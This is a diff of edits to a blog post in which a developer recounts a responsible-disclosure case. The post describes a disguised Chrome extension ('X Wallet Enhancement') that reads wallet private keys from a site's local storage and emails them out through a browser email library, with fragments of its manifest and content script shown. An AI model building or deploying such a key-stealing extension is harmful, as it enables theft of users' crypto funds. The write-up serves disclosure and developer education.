@@ -24,14 +24,14 @@
         
         
           <p>In January 2022, I joined the community of one of the proof-of-stake blockchains.
-To play with what the protocol and its ecosystem offered, I created a wallet account on
-the official website <code>https://wallet.****.org</code>. Apart from general curiosity, I was interested in
+To play with what the protocol and its ecosystem had to offer, I created a wallet account on
+the official website, <code>https://wallet.****.org</code>. Apart from general curiosity, I was interested in
 how they achieved security in a browser, especially in the age of extensions and
 client-side vulnerabilities.</p>
 <p>It turned out that when a user logged in, the wallet application (built in React) generated a set
-of public and private keys and stored them in the browser’s local storage. With my experience of
+of public and private keys and stored them in the browser’s local storage. With my experience in
 building authentication and authorization in distributed systems, I knew this was not the best
-thing to do – in general, it’s easy for a browser extension and client-side code to read data
+thing to do — in general, it’s easy for browser extensions and client-side code to read data
 from local storage<sup class="footnote-reference"><a href="#1">1</a></sup>.</p>
 <p>To prove this, I decided to <a rel="noopener external" target="_blank" href="https://developer.chrome.com/docs/extensions/mv3/getstarted/development-basics/">write a simple extension for Chrome</a> that would retrieve keys from a victim’s browser and send them to my
 anonymous email address.</p>
@@ -41,7 +41,7 @@ anonymous email address.</p>
 <span class="giallo-l"><span>├── email.min.js</span></span>
 <span class="giallo-l"><span>├── index.html</span></span>
 <span class="giallo-l"><span>└── manifest.json</span></span></code></pre>
-<p>The main files are the <code>manifest.json</code> and <code>content.js</code>. The former is essential for installing the extension.</p>
+<p>The main files are <code>manifest.json</code> and <code>content.js</code>. The former is essential for installing the extension.</p>
 <pre class="giallo z-code" ><code data-lang="json"><span class="giallo-l"><span>{</span></span>
 <span class="giallo-l"><span class="z-5">  &quot;name&quot;</span><span>:</span><span class="z-2"> &quot;X Wallet Enhancement&quot;</span><span>,</span></span>
 <span class="giallo-l"><span class="z-5">  &quot;version&quot;</span><span>:</span><span class="z-2"> &quot;1.0&quot;</span><span>,</span></span>
@@ -58,7 +58,7 @@ anonymous email address.</p>
 <span class="giallo-l"><span>    }</span></span>
 <span class="giallo-l"><span>  ]</span></span>
 <span class="giallo-l"><span>}</span></span></code></pre>
-<p><code>email.min.js</code> is just a client library from one of the cloud services that allows you to send
+<p><code>email.min.js</code> is just a client library from one of the cloud services that allow you to send
 email directly from a browser without any server code. <code>index.html</code> is a blank HTML page that
 displays nothing. The wallet hijacking logic lived in the <code>content.js</code> file:</p>
 <pre class="giallo z-code" ><code data-lang="javascript"><span class="giallo-l"><span class="z-1">emailjs</span><span>.</span><span class="z-1">init</span><span>(</span><span class="z-2">&#39;user_****&#39;</span><span>);</span><span class="z-6 z-i"> // instantiating an email delivery service</span></span>
@@ -81,24 +81,24 @@ displays nothing. The wallet hijacking logic lived in the <code>content.js</code
 <span class="giallo-l"><span class="z-1">    console</span><span>.</span><span class="z-1">error</span><span>(</span><span class="z-1">JSON</span><span>.</span><span class="z-1">stringify</span><span>(</span><span class="z-1">err</span><span>));</span></span>
 <span class="giallo-l"><span> });</span></span></code></pre>
 <p>Yes, such a dummy script.</p>
-<p>I packed all four files into a zip archive and kindly asked my friend, who also had
+<p>I packed all four files into a ZIP archive and kindly asked my friend, who also had
 a wallet at <code>https://wallet.***.org</code>, to install my creation in his browser
-(pretending to do some social engineering). Before doing so, I told him about my findings and
-the theory I was trying to prove. He was happy to help, and the public and private keys of
-this wallet account appeared in my inbox a few seconds after the browser extension was installed.
+(pretending to do some social engineering). I’d already told him about my findings and
+the theory I was trying to prove. He was happy to help, and the public and private keys for
+his wallet account appeared in my inbox a few seconds after the browser extension was installed.
 Next, I saved the keys to local storage in my browser and opened the wallet website.</p>
-<p>Surprisingly, my friend’s crypto-wallet balance was available to me, along with an option to
-withdraw the funds. During a Zoom call with my victim friend, I transferred some of his funds to
-an anonymous account and back. It was mind-blowing! A new, promising blockchain that had recently
-closed an investment round had a major vulnerability in its wallet. Worst of all, they had 2-factor
+<p>Surprisingly, I could see my friend’s crypto wallet balance and had the option to
+withdraw the funds. During a Zoom call with my friend, the “victim,” I transferred some of his funds to
+an anonymous account and back. It was mind-blowing! A promising new blockchain that had recently
+closed an investment round had a major vulnerability in its wallet. Worst of all, they had two-factor
 authentication for users. Of course, not many people would activate it right away, and many didn’t.</p>
-<p>As an ethical developer, I created a vulnerability report, including the source code of
+<p>As an ethical developer, I wrote a vulnerability report that included the source code of
 the browser extension and my thoughts on how to improve the security of the web application.
 It was sent directly to the security team’s email address on January 18. A few days later,
 I had a call with the CISO of the blockchain protocol, who assured me that they were aware of
 the issue and would address it in the next release. I was a little disappointed with the speed of
 the response to the incident. Two days is an eternity when one speaks about users’ money.
-Nevertheless, the blockchain developers granted me their tokens in an amount equivalent to 1,000 USDT.</p>
+Nevertheless, the blockchain developers gave me the equivalent of 1,000 USDT in their own tokens.</p>
 <aside class="callout callout-warning" aria-label="Advice for application developers">
   <div class="callout-title">
     Advice for application developers
